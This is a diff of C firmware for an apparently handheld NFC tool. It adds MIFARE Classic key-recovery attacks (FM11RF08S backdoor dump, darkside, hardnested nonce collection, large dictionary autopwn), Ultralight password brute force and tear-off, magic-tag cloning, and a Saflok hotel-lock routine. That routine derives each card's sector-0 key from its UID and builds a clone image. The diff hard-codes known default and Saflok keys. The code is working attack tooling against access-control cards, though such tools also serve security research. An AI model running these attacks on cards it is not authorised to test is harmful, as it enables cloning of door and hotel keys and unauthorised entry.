@@ -15,6 +15,7 @@
 
 #include <stdio.h>
 #include <string.h>
+#include <strings.h>        /* strncasecmp — B1 ISO-DEP identity type-string match */
 #include <sys/stat.h>       /* mkdir / stat — TL13 session-trace SD file */
 
 #include "usb_gadget.h"     /* nocsif_usb_gadget_claim_sd — own /sd vs USB-MSC for the TL13 trace writer */
@@ -27,9 +28,12 @@
 #include "hal/spi_ll.h"             /* W5-E2b: bare-metal GPSPI3 register path for the FDT-critical loop */
 #include "esp_log.h"
 #include "esp_random.h"     /* esp_random — UL-C 3DES AUTHENTICATE RndA (T6, D5) */
+#include "esp_rom_sys.h"    /* esp_rom_delay_us — UL tear-off field-cut timing (nfc_ul tear primitive) */
 
 #include "power.h"          /* nocsif_power_nfc_rail */
 #include "sdcard.h"         /* nocsif_sdcard_lock / _unlock (shared SPI3) */
+#include "haptic.h"         /* #4 recovery feedback — card-detect + run-complete buzz          */
+#include "audio.h"          /* #4 recovery feedback — audio cue (alert channel on no-haptic units) */
 #include "reliability.h"    /* nocsif_reliability_safe_mode */
 #include "freertos/idf_additions.h" /* xTaskCreateWithCaps — PSRAM worker stack (RAM Phase A2) */
 #include "esp_heap_caps.h"          /* MALLOC_CAP_SPIRAM */
@@ -44,9 +48,14 @@
 #include "rfal_nfc.h"
 #include "rfal_mf1.h"      /* T7: MIFARE Classic CRYPTO1 auth + block read (dictionary dump) */
 #include "mfkey32.h"       /* P3: on-watch mfkey32 sector-key solver */
+#include "nfc_fm11rf08s.h" /* Fudan FM11RF08S / FM11RF08 backdoor dump + static-nested recovery */
+#include "nfc_darkside.h"  /* TL16: darkside card-only key recovery (RF collection drives the solver) */
+#include "nfc_hardnested_collect.h" /* TL5: hardnested nonce collection + Proxmark3 file serialization */
 #include "keydict.h"       /* TL6: the active MIFARE Classic key dictionary (std/extended/custom) */
+#include "saflok.h"        /* #4: Saflok/dormakaba MFC 1K basic-access decoder (UID->key, decrypt)  */
 #include "nfc_store.h"     /* K2: per-record recovered-key blob (keys attach to the saved tag)   */
 #include "ndef.h"          /* WR5/6/7/8/19: NDEF record serialisers (the compose UI builds; we write) */
+#include "nfc_ul.h"        /* UL: MIFARE Ultralight / NTAG parallel path — detect + dump + PWD + tear-off */
 
 #include "iclass_crypto.h" /* PC2/PC7: iCLASS key diversification + reader MAC + iClass CRC */
 
@@ -109,6 +118,10 @@ static volatile size_t s_dump_len;
 /* Read-flow state machine (nocsif_nfc_scan_state_t). */
 static volatile int    s_scan_state;   /* NOCSIF_NFC_SCAN_* */
 static volatile bool   s_scan_on;      /* UI wants the auto-detect loop running */
+/* W4b card-present signal: set by the failure-path presence probe so the Read screen can tell
+ * "something is in the field but I couldn't read it" (positioning / unsupported) apart from
+ * "nothing there". -1 unknown, 0 nothing answered any HF tech, 1 a card answered a tech. */
+static volatile int    s_card_present = -1;
 static void set_scan_state(nocsif_nfc_scan_state_t s) { s_scan_state = (int)s; }
 
 /* ---- module state ----------------------------------------------------------------- */
@@ -142,14 +155,33 @@ static volatile bool          s_solve_req;        /* next wake runs the mfkey32 
 static volatile bool          s_solve_selftest_req; /* next wake runs the mfkey32 known-answer self-test (P3)  */
 static volatile bool          s_nested_recover_req; /* next read drives the on-watch nested recovery (TL3/TL4) */
 static volatile bool          s_nested_selftest_req;/* next wake runs the nested solver known-answer self-test */
+static volatile bool          s_darkside_selftest_req;/* next wake runs the darkside (TL16) known-answer self-test */
 static volatile bool          s_emu_selftest_req;   /* next wake runs the W5-E2 responder cipher known-answer test */
 static volatile bool          s_autopwn_req;      /* next read drives the TL18 autopwn orchestration (dict->nested) */
+static volatile bool          s_darkside_rf_req;  /* next read fires TL16 darkside straight at the card (skip dict) */
+static volatile bool          s_fm11_req;         /* next read drives the Fudan FM11RF08S backdoor dump + static-nested */
 static volatile int           s_test_result;      /* nocsif_nfc_test_t verdict of the last self-test (PENDING=0) */
 static volatile int           s_solve_state;      /* nocsif_nfc_solve_state_t (UI-polled) */
 static volatile int           s_nested_state;     /* nocsif_nfc_nested_state_t (UI-polled) */
 static nocsif_nfc_nested_t    s_nested;           /* nested-recovery result, polled by the Key Recovery screen */
 static volatile int           s_autopwn_state;    /* nocsif_nfc_autopwn_state_t (UI-polled) */
 static nocsif_nfc_autopwn_t   s_autopwn;          /* autopwn result, polled by the Key Recovery screen */
+static nocsif_fm11_result_t   s_fm11_res;         /* last FM11RF08S / FM11RF08 run result (bridge-pollable) */
+static const rfalNfcDevice   *s_fm11_cur_dev;     /* scope: set by classic_fm11_run for the RF shim calls */
+
+/* TL5 — hardnested nonce collection (hardened cards; recovery runs off-watch). Params latched by the
+ * request setter, consumed by the worker's classic_hardnested_collect(); the serialized Proxmark3 file
+ * accumulates in s_hardnested (PSRAM), fetched over the bridge once the state reaches DONE. */
+static volatile bool          s_hardnested_req;        /* next read drives hardnested collection             */
+static volatile int           s_hardnested_state;      /* nocsif_nfc_hardnested_state_t (bridge-polled)      */
+static volatile uint32_t      s_hardnested_collected;  /* nonces captured so far (live)                      */
+static uint8_t                s_hn_anchor_block;       /* known-key block (the auth anchor)                  */
+static uint8_t                s_hn_anchor_cmd;         /* RFAL_MF1_AUTH_KEY_A / _B for the anchor            */
+static uint8_t                s_hn_anchor_key[RFAL_MF1_KEY_LEN];
+static uint8_t                s_hn_trg_block;          /* target (hardened) block                            */
+static uint8_t                s_hn_trg_cmd;            /* RFAL_MF1_AUTH_KEY_A / _B for the target            */
+static uint32_t               s_hn_count;              /* requested nonce count                              */
+static nocsif_hardnested_t    s_hardnested;            /* collector + serialized nonce file (PSRAM)          */
 
 /* UID presented while emulating a MIFARE Classic for the reader-auth capture (mfkey32 P1). A fixed
  * default for now; a later increment lets the UI / bridge pick a saved tag's UID to impersonate. */
@@ -225,6 +257,24 @@ static void nfc_keys_flush(void)
     }
 }
 
+/* #4 — recovery feedback. The owner wants a buzz when a card lands on the reader as a recovery run
+ * begins, and a long buzz when the run finishes. The DRV2605 haptic is dead on some units (audio is
+ * the alert channel there), so drive BOTH: the haptic effect (nocsif_haptic_play self-skips when the
+ * chip is absent or the master Haptics gate is off) AND the matching audio cue (the reliable eyes-free
+ * signal, gated only by the Sounds master). detect = CLICK + WAKE blip; done = the 750 ms ALERT buzz. */
+static void nfc_recovery_feedback(bool done)
+{
+    nocsif_haptic_play(done ? NOCSIF_HAPTIC_ALERT : NOCSIF_HAPTIC_CLICK);
+    nocsif_audio_cue(done ? NOCSIF_AUDIO_ALERT : NOCSIF_AUDIO_WAKE);
+}
+
+/* Set while classic_autopwn owns the run, so its internal nested phase doesn't fire a second
+ * detect/complete cue — autopwn gives one detect at the start and one complete buzz at the end. */
+static bool s_autopwn_active = false;
+/* True once a standalone nested run has fired its card-detect cue, so the matching complete buzz only
+ * fires for a run that actually started (never on a no-card / "run the dictionary first" early exit). */
+static bool s_nested_detect_fired = false;
+
 /* ---- Tag write engine (WR12/WR13/WR17) -------------------------------------------------
  * The UI stages one write (family + block span + bytes) via nocsif_nfc_write_blocks(), which
  * copies it here and notifies the worker; do_write() consumes s_write_req and fills s_wr. The
@@ -254,6 +304,27 @@ static bool                   s_ndef_verify;       /* WR17 read-back requested  
 static volatile uint16_t      s_ndef_len;          /* composed message length                 */
 static uint8_t               *s_ndef_msg;          /* PSRAM staging buffer (NOCSIF_NDEF_MSG_MAX) */
 
+/* ---- UL — MIFARE Ultralight / NTAG21x attacks (PWD_AUTH recovery + EEPROM tear-off) ----------
+ * Same request idiom as the Classic attacks: a trigger sets a request flag + wakes the worker; the
+ * flag is consumed in identify_and_read's Type-2 branch (do_read's one-shot path), which routes the
+ * activated tag to nfc_ul via an ops vtable (ul_make_ops). Results are published to the double-free
+ * snapshots below and polled by the UI / bridge. The staged parameters are tiny (BSS-cheap, #314). */
+static volatile bool            s_ul_pwd_req;       /* next read runs the PWD_AUTH recovery            */
+static volatile bool            s_ul_tear_req;      /* next read runs the tear-off                     */
+static volatile bool            s_ul_cancel;        /* request a running brute / multi-cycle tear stop */
+static volatile int             s_ul_pwd_state;     /* nocsif_nfc_ul_state_t (PWD, UI-polled)          */
+static volatile int             s_ul_tear_state;    /* nocsif_nfc_ul_state_t (tear, UI-polled)         */
+static nocsif_ul_pwd_result_t   s_ul_pwd;           /* PWD recovery result                             */
+static nocsif_ul_tear_result_t  s_ul_tear;          /* tear-off result                                 */
+static bool                     s_ul_pwd_brute;     /* staged: brute walk vs dictionary                */
+static uint32_t                 s_ul_brute_start;   /* staged: first brute candidate                   */
+static uint32_t                 s_ul_brute_count;   /* staged: brute candidate count (clamped)         */
+static uint8_t                  s_ul_tear_page;     /* staged: tear target page                        */
+static uint8_t                  s_ul_tear_data[4];  /* staged: bytes the torn WRITE carries            */
+static uint32_t                 s_ul_tear_us;       /* staged: tear delay (us after the command)       */
+static uint32_t                 s_ul_tear_cycles;   /* staged: tear cycles                             */
+static int64_t                  s_ul_deadline_us;   /* wall-clock budget for the running attack (0=off)*/
+
 /* ---- RD23 / WR9-WR11 — magic-tag detect + UID write / clone / wipe ----------------------
  * The probe and the write/clone/wipe ops run on the worker behind these flags (same request
  * pattern as the write engine). The write ops REUSE the write-engine result (s_wr / s_wr_state)
@@ -262,6 +333,7 @@ static uint8_t               *s_ndef_msg;          /* PSRAM staging buffer (NOCS
  * BSS cost here stays tiny (within the #314 static-RAM budget guard). */
 static volatile bool            s_magic_probe_req;  /* next worker wake runs do_magic_probe()      */
 static volatile bool            s_magic_write_req;  /* next worker wake runs do_magic()            */
+static volatile bool            s_magic_gen3_lock_req; /* next worker wake runs do_magic_gen3_lock() */
 static volatile int             s_magic_state;      /* nocsif_nfc_magic_state_t (probe, UI-polled) */
 static nocsif_nfc_magic_t       s_magic[2];         /* double-buffered probe result                */
 static volatile int             s_magic_i;
@@ -425,6 +497,7 @@ nocsif_nfc_test_t nocsif_nfc_selftest_result(void) { return (nocsif_nfc_test_t)s
 const nocsif_nfc_info_t *nocsif_nfc_last_info(void) { return &s_info[s_info_i]; }
 size_t nocsif_nfc_last_dump(const uint8_t **buf) { if (buf) { *buf = s_dump; } return s_dump_len; }
 nocsif_nfc_scan_state_t nocsif_nfc_scan_state(void) { return (nocsif_nfc_scan_state_t)s_scan_state; }
+int nocsif_nfc_card_present(void) { return s_card_present; }
 nocsif_nfc_cap_state_t nocsif_nfc_capture_state(void) { return (nocsif_nfc_cap_state_t)s_cap_state; }
 const nocsif_nfc_capture_t *nocsif_nfc_last_capture(void) { return &s_cap; }
 nocsif_nfc_solve_state_t nocsif_nfc_solve_state(void) { return (nocsif_nfc_solve_state_t)s_solve_state; }
@@ -432,6 +505,19 @@ nocsif_nfc_nested_state_t nocsif_nfc_nested_state(void) { return (nocsif_nfc_nes
 const nocsif_nfc_nested_t *nocsif_nfc_last_nested(void) { return &s_nested; }
 nocsif_nfc_autopwn_state_t nocsif_nfc_autopwn_state(void) { return (nocsif_nfc_autopwn_state_t)s_autopwn_state; }
 const nocsif_nfc_autopwn_t *nocsif_nfc_last_autopwn(void) { return &s_autopwn; }
+nocsif_nfc_hardnested_state_t nocsif_nfc_hardnested_state(void) { return (nocsif_nfc_hardnested_state_t)s_hardnested_state; }
+uint32_t nocsif_nfc_hardnested_collected(void) { return s_hardnested_collected; }
+uint32_t nocsif_nfc_hardnested_target(void) { return s_hn_count; }
+bool nocsif_nfc_hardnested_blob(const uint8_t **out, size_t *len)
+{
+    if (s_hardnested_state != (int)NOCSIF_NFC_HARDNESTED_DONE) { return false; }
+    size_t n = 0;
+    const uint8_t *p = nocsif_hardnested_blob(&s_hardnested, &n);
+    if (p == NULL || n == 0) { return false; }
+    if (out) { *out = p; }
+    if (len) { *len = n; }
+    return true;
+}
 const nocsif_nfc_learned_t *nocsif_nfc_last_learned(void) { return &s_learned; }
 void nocsif_nfc_set_key_record(uint8_t id) { s_key_rec = id; }
 nocsif_nfc_wr_state_t nocsif_nfc_write_state(void) { return (nocsif_nfc_wr_state_t)s_wr_state; }
@@ -1261,10 +1347,11 @@ static void tdes2_block(int decrypt, const uint8_t key[16], const uint8_t in[8],
  * UL_C_SEND_ENCRYPTS to 0 — that selects the alternative DESFire-D40 "decrypt-to-send" CBC
  * convention. It is the one bit of this handshake that can't be settled without a tag in hand. */
 #define UL_C_SEND_ENCRYPTS 1
-static uint8_t ulc_auth_default_key(void)
+/* The published UL-C factory transport key (the "BREAKMEIFYOUCAN!" Semnox byte order). */
+static const uint8_t ULC_FACTORY_KEY[16] = { 0x49,0x45,0x4D,0x4B,0x41,0x45,0x52,0x42,
+                                             0x21,0x4E,0x41,0x43,0x55,0x4F,0x59,0x46 };
+static uint8_t ulc_auth_try(const uint8_t K[16])
 {
-    static const uint8_t K[16] = { 0x49,0x45,0x4D,0x4B,0x41,0x45,0x52,0x42,
-                                   0x21,0x4E,0x41,0x43,0x55,0x4F,0x59,0x46 };  /* "BREAKMEIFYOUCAN!" */
     uint8_t tx[17], rx[32]; uint16_t rl = 0;
 
     tx[0] = 0x1A; tx[1] = 0x00;
@@ -1295,6 +1382,31 @@ static uint8_t ulc_auth_default_key(void)
     for (int i = 0; i < 8; i++) { RndAr[i] ^= ek2[i]; }         /* CBC IV = last sent block ek2     */
     uint8_t exp[8]; for (int i = 0; i < 8; i++) { exp[i] = RndA[(i + 1) & 7]; }
     return (memcmp(RndAr, exp, 8) == 0) ? 2 : 1;
+}
+
+/* UL-C 3DES AUTHENTICATE probe with the factory default key first, then the built-in UL-C dictionary
+ * (KD_ULC — the published Momentum/Proxmark 16-byte 2K-3DES keys). Returns 0 (not UL-C / no 0x1A
+ * challenge), 1 (UL-C present but no known key opened it), 2 (factory default authenticated) or 3 (a
+ * DICTIONARY key authenticated — *key_idx gets its KD_ULC index). NEVER reveals or changes the key; a
+ * health / clone indicator only. Bounded: the dictionary is ~50 keys and each attempt is two short
+ * frames (no field cycle), so the whole probe is well under the read budget. The 0x1A handshake is
+ * re-issued per key (the first phase is non-committal; only a wrong 0xAF reply is rejected), which the
+ * UL-C spec allows; if a tag desyncs after a rejected key on hardware, re-select between tries. */
+static uint8_t ulc_auth_probe(int16_t *key_idx)
+{
+    if (key_idx) { *key_idx = -1; }
+    uint8_t r = ulc_auth_try(ULC_FACTORY_KEY);
+    if (r != 1) { return r; }                 /* 0 = not UL-C, 2 = factory default opened it */
+
+    int n = nocsif_keydict_ulc_count();       /* factory rejected -> walk the UL-C dictionary */
+    for (int i = 0; i < n; i++) {
+        uint8_t K[NOCSIF_KEYDICT_ULC_KEY_LEN];
+        if (!nocsif_keydict_ulc_get(i, K)) { continue; }
+        uint8_t ri = ulc_auth_try(K);
+        if (ri == 0) { break; }               /* tag dropped off the bus — stop */
+        if (ri == 2) { if (key_idx) { *key_idx = (int16_t)i; } return 3; }
+    }
+    return 1;                                  /* present, but no known key */
 }
 
 /* NTAG21x read counter (READ_CNT 0x39 02 -> 3 bytes LE) + READ_SIG (0x3C 00 -> 32-byte ECC
@@ -1596,6 +1708,25 @@ static bool nfca_fresh_select(const rfalNfcDevice *dev)
     return nfca_reselect(dev);                      /* card is now IDLE — WUPA + SELECT */
 }
 
+/* Dictionary-tier + safety-backstop controls for the dump, set by classic_dump / classic_autopwn.
+ *  - s_dump_big_tier: when set, a full_scan search draws from the BIG tier (custom+std+ext+KD_BIG,
+ *    ~2525 keys) instead of the small scan set (~50). Only the EXPLICIT autopwn/"Recover keys" action
+ *    turns this on; the per-tap auto read leaves it false, so a tap never runs thousands of keys.
+ *  - s_dump_backstop_us: #6 — NOT a functional cap. The old hard 30/60 s walls are gone; the dump now
+ *    releases the SD/SPI3 lock + feeds the WDT between sectors (cooperative), so a long recovery no
+ *    longer starves SD or trips the task-watchdog and runs to completion with a progress bar. This is
+ *    only a last-resort guard against a wedged card (an auth that somehow never advances): generous on
+ *    the explicit path (minutes), tighter on the opportunistic per-tap read so a tap stays snappy. It
+ *    is checked INSIDE the key loop too, so a single fully-diversified sector can't spin past it.
+ *    0 = disarmed (the nested/anchor callers that pass full_scan=false run with no backstop).
+ *  - s_dump_keys_tried: running count of dictionary auth attempts this dump, mirrored into
+ *    s_autopwn.keys_tried for the live "keys tried" readout on the Key Recovery panel. */
+static bool     s_dump_big_tier    = false;
+static int64_t  s_dump_backstop_us = 0;
+static uint32_t s_dump_keys_tried  = 0;
+static bool     s_dump_tap_escalate  = false; /* set only during the per-tap big-dict gap-fill (auto-escalate) */
+static uint64_t s_dump_recovered_mask = 0;    /* bit per sector opened this read; the tap gap-fill skips set bits */
+
 /* Try one key against a block, re-selecting first. `attempt==0` power-cycles the field (the card may
  * still be CRYPTO1-authenticated from the previous sector/search, which a plain WUPA cannot clear);
  * later attempts only recover from the HALT a wrong-key auth leaves, which the cheap WUPA handles.
@@ -1605,6 +1736,7 @@ static ReturnCode classic_try_key(const rfalNfcDevice *selDev, const rfalNfcDevi
 {
     bool sel = (attempt == 0) ? nfca_fresh_select(selDev) : nfca_reselect(selDev);
     if (!sel) { return ERR_IO; }                        /* card gone / bus fault — stop the search */
+    s_dump_keys_tried++;                                /* #6 live progress — one dictionary auth attempt */
     rfalMf1CryptoState st;
     return s_mf1->authenticate(&st, authDev, blockNo, key, authCmd);
 }
@@ -1616,10 +1748,13 @@ static ReturnCode classic_try_key(const rfalNfcDevice *selDev, const rfalNfcDevi
  * the std/extended base per the TL6 mode), skipping any priority key to avoid re-trying. Re-selects
  * before every attempt (a failed CRYPTO1 auth mutes the card). Yields to the idle task periodically so
  * a large dictionary can't starve the WDT. `out` may be NULL when the caller only needs the yes/no. */
+/* `full_scan` = dictionary-on-read: iterate the WHOLE built-in dictionary (custom + std + ext),
+ * regardless of the user's keydict mode, so an auto Classic read matches Flipper's broad dict-on-read
+ * (OFF still tries nothing). false keeps the active-mode set, for the explicit recovery operations. */
 static bool classic_find_key(const rfalNfcDevice *selDev, const rfalNfcDevice *authDev,
                              uint8_t blockNo, uint8_t authCmd,
                              const uint8_t (*prio)[RFAL_MF1_KEY_LEN], size_t nPrio,
-                             uint8_t out[RFAL_MF1_KEY_LEN])
+                             uint8_t out[RFAL_MF1_KEY_LEN], bool full_scan)
 {
     size_t attempt = 0;
 
@@ -1628,16 +1763,25 @@ static bool classic_find_key(const rfalNfcDevice *selDev, const rfalNfcDevice *a
         if (r == ERR_IO)   { return false; }
         if (r == ERR_NONE) { if (out) { memcpy(out, prio[pi], RFAL_MF1_KEY_LEN); } return true; }
     }
-    int ndict = nocsif_keydict_count();
+    bool big   = full_scan && (s_dump_big_tier || s_dump_tap_escalate);
+    int  ndict = big       ? nocsif_keydict_scan_big_count()
+               : full_scan ? nocsif_keydict_scan_count()
+                           : nocsif_keydict_count();
     for (int ki = 0; ki < ndict; ki++) {
+        if (s_dump_backstop_us != 0 && esp_timer_get_time() > s_dump_backstop_us) { return false; }
         uint8_t key[RFAL_MF1_KEY_LEN];
-        if (!nocsif_keydict_get(ki, key)) { continue; }
+        if (!(big       ? nocsif_keydict_scan_big_get(ki, key)
+            : full_scan ? nocsif_keydict_scan_get(ki, key)
+                        : nocsif_keydict_get(ki, key))) { continue; }
         bool already = false;                           /* already tried as a priority key? */
         for (size_t pi = 0; pi < nPrio; pi++) {
             if (memcmp(prio[pi], key, RFAL_MF1_KEY_LEN) == 0) { already = true; break; }
         }
         if (already) { continue; }
-        if ((attempt & 0x1FU) == 0x1FU) { vTaskDelay(1); }   /* feed the idle task every ~32 attempts */
+        if ((attempt & 0x1FU) == 0x1FU) {
+            vTaskDelay(1);                               /* feed the idle task every ~32 attempts (WDT)  */
+            if (s_dump_big_tier) { s_autopwn.keys_tried = s_dump_keys_tried; }  /* #6 live "keys tried" */
+        }
         ReturnCode r = classic_try_key(selDev, authDev, blockNo, authCmd, key, attempt++);
         if (r == ERR_IO)   { return false; }
         if (r == ERR_NONE) { if (out) { memcpy(out, key, RFAL_MF1_KEY_LEN); } return true; }
@@ -1647,8 +1791,10 @@ static bool classic_find_key(const rfalNfcDevice *selDev, const rfalNfcDevice *a
 
 /* Dictionary-dump an activated MIFARE Classic into s_dump (block N at s_dump[N*16]). Fills in the
  * mf_sectors_* counters + writable hint and returns the sector count recovered. */
-static int classic_dump(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
+static int classic_dump(const rfalNfcDevice *dev, nocsif_nfc_info_t *in, bool escalate_fill = false)
 {
+    s_dump_backstop_us = 0;                 /* cleared until armed below (early-return safe)             */
+    s_dump_keys_tried  = 0;                 /* #6 reset the live "keys tried" counter for this dump      */
     if (s_mf1 == NULL) { return 0; }
     if (dev->nfcid == NULL || dev->nfcidLen < 4U) {
         publish_readout("MIFARE Classic \xC2\xB7 dictionary dump needs a UID.");
@@ -1672,7 +1818,10 @@ static int classic_dump(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
 
     uint16_t totalBytes = (uint16_t)in->mem_bytes;
     if (totalBytes == 0 || totalBytes > s_dump_cap) { totalBytes = (uint16_t)s_dump_cap; }
-    memset(s_dump, 0, totalBytes);                      /* unrecovered blocks stay 0 in the image */
+    if (!escalate_fill) {
+        memset(s_dump, 0, totalBytes);                  /* unrecovered blocks stay 0 in the image */
+        s_dump_recovered_mask = 0;                      /* fresh sweep — no sector opened yet       */
+    }
     s_dump_len = totalBytes;
 
     /* Keys recovered so far — tried first on later sectors (most cards reuse a few keys card-wide),
@@ -1681,23 +1830,59 @@ static int classic_dump(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
     uint8_t seen[80][RFAL_MF1_KEY_LEN];
     size_t  nSeen = 0;
 
-    /* Overall wall budget: the active dictionary can now be operator-grown (TL6: custom keys + the
-     * extended set), so bound the whole dump so it can't hold the SD/SPI3 lock indefinitely on a
-     * fully-diversified card. Fail safe — on timeout we stop and report the partial recovery. */
-    const int64_t DUMP_BUDGET_US = 30000000;            /* ~30 s */
+    /* #6 — the old hard 30/60 s functional walls are gone: the explicit recovery now runs to completion
+     * with a progress bar. Two mechanisms replace them, so completion no longer starves SD or trips the
+     * task-watchdog:
+     *   (a) cooperative lock release — between sectors we drop the shared SD/SPI3 lock + vTaskDelay so a
+     *       pending SD transfer gets the bus (no more "/sd lock held N ms by nfc"), then re-take it (the
+     *       next sector re-selects with a full field power-cycle, so the dropped inter-sector session is
+     *       harmless). This mirrors scan_loop's per-cycle release and the field-meter loop's pattern.
+     *   (b) s_dump_backstop_us — NOT a functional cap: a generous last-resort guard against a wedged card
+     *       (minutes on the explicit big-tier path; the per-tap opportunistic read keeps a tight bound so
+     *       a tap stays snappy). Checked at each sector boundary AND inside classic_find_key. */
+    const int64_t DUMP_BACKSTOP_US = escalate_fill  ? 60000000  :             /* 60 s one-time tap gap-fill dig */
+                                     s_dump_big_tier ? 600000000 : 25000000;  /* 10 min guard / 25 s tap        */
     int64_t t_start = esp_timer_get_time();
-    bool    timed_out = false;
+    s_dump_backstop_us  = t_start + DUMP_BACKSTOP_US;
+    s_dump_tap_escalate = escalate_fill;               /* classic_find_key draws the big tier while set */
+    bool    hit_backstop = false;
+    if (s_dump_big_tier) {                              /* #6 arm the live progress panel for this run   */
+        s_autopwn.sectors_total   = numSectors;
+        s_autopwn.sectors_scanned = 0;
+        s_autopwn.keys_tried      = 0;
+    }
 
-    int recovered = 0, blocksRead = 0;
+    int recovered  = escalate_fill ? (int)in->mf_sectors_found : 0;  /* gap-fill adds to the fast-pass tally */
+    int blocksRead = escalate_fill ? (int)in->read_blocks      : 0;
     for (uint8_t sec = 0; sec < numSectors; sec++) {
+        /* tap gap-fill: this sector was already opened by the fast pass (or saflok) — keep its image. */
+        if (escalate_fill && (s_dump_recovered_mask & (1ULL << sec))) { continue; }
+        /* #6 cooperative yield between sectors: release the SD lock so other tasks' SD I/O can run, feed
+         * the WDT, and publish live progress. Skipped before the first sector (we hold the lock fresh). */
+        if (sec > 0) {
+            if (s_dump_big_tier) {
+                s_autopwn.sectors_scanned = sec;
+                s_autopwn.sectors_found   = (uint8_t)recovered;
+                s_autopwn.keys_tried      = s_dump_keys_tried;
+            }
+            nocsif_sdcard_unlock();
+            vTaskDelay(pdMS_TO_TICKS(2));               /* a context switch so a waiter grabs the bus     */
+            while (!nocsif_sdcard_lock(1000)) { /* the caller expects the lock held on return */ }
+        }
         int16_t first = RfalMf1Class::sectorFirstBlock(sec);
         uint8_t cnt   = RfalMf1Class::sectorBlockCount(sec);
         if (first < 0 || cnt == 0) { continue; }
-        if (esp_timer_get_time() - t_start > DUMP_BUDGET_US) { timed_out = true; break; }
+        if (esp_timer_get_time() - t_start > DUMP_BACKSTOP_US) { hit_backstop = true; break; }
 
         uint8_t kA[RFAL_MF1_KEY_LEN], kB[RFAL_MF1_KEY_LEN];
-        bool haveA = classic_find_key(dev, &authDev, (uint8_t)first, RFAL_MF1_AUTH_KEY_A, seen, nSeen, kA);
-        bool haveB = classic_find_key(dev, &authDev, (uint8_t)first, RFAL_MF1_AUTH_KEY_B, seen, nSeen, kB);
+        bool haveA = classic_find_key(dev, &authDev, (uint8_t)first, RFAL_MF1_AUTH_KEY_A, seen, nSeen, kA, true);
+        /* Tap gap-fill: once key A opens the sector, do NOT burn a full big-dictionary sweep hunting a key B
+         * that is usually absent from every dictionary. That fruitless per-sector big sweep (~15 s each) is
+         * what pushed a 4K card past the escalation backstop with sectors still locked. A cheap active-set
+         * pass (the priority list + custom/STD/EXT) still catches a reused/common key B for the clone image.
+         * If key A did NOT open the sector we keep the full sweep — key B may be the only way in. */
+        bool bFull = !escalate_fill || !haveA;
+        bool haveB = classic_find_key(dev, &authDev, (uint8_t)first, RFAL_MF1_AUTH_KEY_B, seen, nSeen, kB, bFull);
         const uint8_t *useKey = haveA ? kA : (haveB ? kB : NULL);
         uint8_t        useCmd = haveA ? RFAL_MF1_AUTH_KEY_A : RFAL_MF1_AUTH_KEY_B;
 
@@ -1712,6 +1897,7 @@ static int classic_dump(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
 
         if (useKey == NULL) { continue; }               /* sector not recovered */
         recovered++;
+        s_dump_recovered_mask |= (1ULL << sec);          /* mark opened — the tap gap-fill skips it */
 
         /* Fresh auth for a clean crypto session, then read the whole sector. The keyB search above may
          * have left the card authenticated, so power-cycle the field (not just WUPA) before re-selecting. */
@@ -1739,16 +1925,84 @@ static int classic_dump(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
         ESP_LOGW(TAG, "  sector %2u: key %s = %02X%02X%02X%02X%02X%02X",
                  sec, haveA ? "A" : "B", useKey[0], useKey[1], useKey[2], useKey[3], useKey[4], useKey[5]);
     }
-    if (timed_out) {
-        ESP_LOGW(TAG, "  dump hit the %d s wall budget at sector scan — partial recovery",
-                 (int)(DUMP_BUDGET_US / 1000000));
+    if (hit_backstop) {
+        ESP_LOGW(TAG, "  dump hit the %d s safety backstop (wedged card?) — partial recovery",
+                 (int)(DUMP_BACKSTOP_US / 1000000));
+    }
+    if (s_dump_big_tier) {                              /* #6 final progress snapshot (bar reaches 100%) */
+        s_autopwn.sectors_scanned = numSectors;
+        s_autopwn.sectors_found   = (uint8_t)recovered;
+        s_autopwn.keys_tried      = s_dump_keys_tried;
     }
 
+    s_dump_backstop_us  = 0;                            /* disarm for the explicit (non-dump) callers    */
+    s_dump_tap_escalate = false;
     in->mf_sectors_found = (uint8_t)recovered;
     in->read_blocks      = (uint16_t)blocksRead;
     in->block_count      = (uint16_t)(totalBytes / RFAL_MF1_BLOCK_LEN);
     if (recovered > 0) { in->writable = 1; }            /* an authenticated sector is read/writable */
     return recovered;
+}
+
+/* T4/#4 — Saflok / dormakaba MIFARE Classic 1K decode. A Saflok 1K diversifies its sector-0 Key A per
+ * card (UID -> KDF), so the generic dictionary dump above never opens sector 0 (where the encrypted
+ * "basic access" record lives), even though the fixed sector-1 key 2A2C13CC242A is a dictionary hit.
+ * Here we derive that per-card key, authenticate sector 0, read the record (block 1 + block 2 byte 0),
+ * splice it into the dump image, and decrypt it. Field extraction happens at render time (ui.c) from
+ * the stored 17-byte decoded record. Pure detection + read; the decoder (saflok.c) is self-contained.
+ * Owner's own hotel keys, authorized testing. Runs only for a 4-byte-UID Classic 1K. */
+static void saflok_try(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
+{
+    if (s_mf1 == NULL || dev->nfcid == NULL) { return; }
+    if (dev->nfcidLen != NOCSIF_SAFLOK_UID_LEN) { return; }   /* Saflok uses 4-byte-UID 1K cards     */
+    if (in->mem_bytes != 1024) { return; }                    /* 1K geometry only (per the plugin)   */
+
+    uint8_t kdf[NOCSIF_SAFLOK_KEY_LEN];
+    nocsif_saflok_key(dev->nfcid, kdf);                       /* UID -> sector-0 Key A               */
+
+    rfalNfcDevice authDev = *dev;                             /* 4-byte UID: auth uses the whole UID */
+
+    /* Authenticate sector 0 (block 0) with the derived key. Success both DETECTS Saflok (the key is
+     * card-specific) and opens the sector that holds the record. */
+    if (!nfca_fresh_select(dev)) { return; }
+    rfalMf1CryptoState st;
+    if (s_mf1->authenticate(&st, &authDev, 0, kdf, RFAL_MF1_AUTH_KEY_A) != ERR_NONE) {
+        return;                                               /* sector-0 KDF auth failed -> not Saflok */
+    }
+
+    uint8_t blk1[RFAL_MF1_BLOCK_LEN], blk2[RFAL_MF1_BLOCK_LEN];
+    if (s_mf1->readBlock(&st, 1, blk1) != ERR_NONE) { return; }
+    if (s_mf1->readBlock(&st, 2, blk2) != ERR_NONE) { return; }
+
+    uint8_t basic[NOCSIF_SAFLOK_BA_LEN];
+    memcpy(basic, blk1, 16);
+    basic[16] = blk2[0];
+
+    /* Splice sector 0 (blocks 1,2) + the derived Key A into the dump image for a complete clone source. */
+    if (s_dump && s_dump_cap >= 64) {
+        memcpy(s_dump + 1 * RFAL_MF1_BLOCK_LEN, blk1, RFAL_MF1_BLOCK_LEN);
